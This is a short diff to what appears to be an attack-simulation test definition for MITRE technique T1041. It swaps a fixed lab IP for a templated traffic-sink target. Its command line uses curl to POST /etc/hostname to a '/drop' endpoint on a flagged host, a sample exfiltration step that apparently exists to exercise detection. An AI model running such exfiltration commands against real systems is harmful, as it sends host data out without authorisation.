@@ -4,7 +4,7 @@ id: ext-exfil-ti
 name: Exfil to TI indicator
 technique: T1041
 generator: external_tool
-target: 192.168.20.9
+target: "{traffic_sink}"
 description: POSTs data to a flagged lab host.
 params:
   command: "curl -s -o /dev/null -X POST --data-binary @/etc/hostname http://{target}/drop"
